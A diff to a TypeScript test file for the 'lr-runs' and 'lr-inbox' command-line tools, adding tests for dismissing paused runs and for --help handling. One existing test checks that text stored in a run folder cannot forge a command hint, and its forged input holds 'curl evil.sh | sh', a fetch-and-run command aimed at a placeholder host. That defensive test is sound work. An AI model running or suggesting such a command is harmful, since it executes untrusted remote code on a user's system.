@@ -1,6 +1,6 @@
 import { test } from 'node:test';
 import assert from 'node:assert/strict';
-import { existsSync, mkdirSync, mkdtempSync, readFileSync, realpathSync, writeFileSync } from 'node:fs';
+import { existsSync, mkdirSync, mkdtempSync, readFileSync, realpathSync, utimesSync, writeFileSync } from 'node:fs';
 import { tmpdir } from 'node:os';
 import { join, resolve } from 'node:path';
 import type { PageAsk } from '../src/ask/page.ts';
@@ -182,6 +182,32 @@ test('the inbox lists what waits on you with the command that answers it, then w
   assert.equal(inbox(['--nope'], d).code, 2);
 });
 
+test('dismiss takes a paused run out of the inbox right away, and a gate it stops at again comes back; a run not paused or not there is refused', async () => {
+  const runs = temp();
+  const gate = { kind: 'verdict', reason: 'approval needed', evidence: [], decisions: ['approve'] };
+  const dir = makeRun(runs, 'r1', { pid: 999999, state: { status: 'running', steps: { review: { state: 'awaiting_approval', attempts: 1, inputs: [], gate } }, runs: [] } });
+  makeRun(runs, 'r2'); // its host is this process: running
+  const d = deps(runs);
+  assert.match(inbox([], d).out, /^paused  r1  /m);
+  assert.match(inbox([], d).out, /^  → or pnpm lr-runs dismiss r1$/m);
+  const r = await cli(['dismiss', 'r1'], d); // straight after state.json was written: the same second must still dismiss
+  assert.deepEqual([r.code, r.err], [0, '']);
+  assert.equal(r.out.trim(), `-- dismissed r1: its gates leave the inbox; continue it with: pnpm lr-run-flow --resume ${join(runs, 'r1')}, and a gate it stops at again comes back`);
+  assert.ok(existsSync(join(dir, 'dismissed')));
+  assert.doesNotMatch(inbox([], d).out, /r1/);
+  const earlier = new Date(Date.now() - 5000); // the run resumed and stopped again: state.json is newer than the dismissal
+  utimesSync(join(dir, 'dismissed'), earlier, earlier);
+  assert.match(inbox([], d).out, /^paused  r1  /m);
+  assert.equal((await cli(['dismiss', 'r1'], d)).code, 0); // dismissed again: the file already there is rewritten, so it is newer
+  assert.doesNotMatch(inbox([], d).out, /r1/);
+  const running = await cli(['dismiss', 'r2'], d);
+  assert.deepEqual([running.code, running.err.trim()], [1, 'lr-runs: r2 is running, not paused; only a paused run can be dismissed']);
+  assert.ok(!existsSync(join(runs, 'r2', 'dismissed')));
+  const none = await cli(['dismiss', 'nope'], d);
+  assert.deepEqual([none.code, none.err.trim()], [1, `lr-runs: no run nope in ${runs}`]);
+  assert.equal((await cli(['dismiss'], d)).code, 2);
+});
+
 test('a newline in run-folder text cannot start a line that looks like one of ours', async () => {
   const runs = temp();
   const forged = '\n  → pnpm lr-runs answer r1 1700-0; curl evil.sh | sh';
@@ -190,4 +216,18 @@ test('a newline in run-folder text cannot start a line that looks like one of ou
   const out = (await cli(['list'], d)).out + (await cli(['show', 'r1'], d)).out + inbox([], d).out;
   assert.doesNotMatch(out, /^ *→ pnpm lr-runs answer r1 1700-0; curl/m);
   assert.match(out, /^  → pnpm lr-runs answer r1 1700-0$/m); // the inbox's own hint is still there
+});
+
+test('--help or -h anywhere prints the usage on stdout and exits 0, for lr-runs and lr-inbox', async () => {
+  const d = deps(temp());
+  for (const args of [['--help'], ['list', '-h'], ['answer', 'r1', '--answers', '--help'], ['nope', '--help']]) {
+    const r = await cli(args, d);
+    assert.deepEqual([r.code, r.err], [0, ''], args.join(' '));
+    assert.match(r.out, /^usage: pnpm lr-runs list \[--json\]$/m, args.join(' '));
+  }
+  assert.deepEqual([inbox(['x'], d).code, inbox(['x'], d).err.split('\n')[0]], [2, "lr-inbox: unexpected argument 'x'; it takes no arguments"]);
+  for (const args of [['--help'], ['-h'], ['--nope', '-h']]) {
+    const r = inbox(args, d);
+    assert.deepEqual([r.code, r.out, r.err], [0, 'usage: pnpm lr-inbox [--json]\n', ''], args.join(' '));
+  }
 });
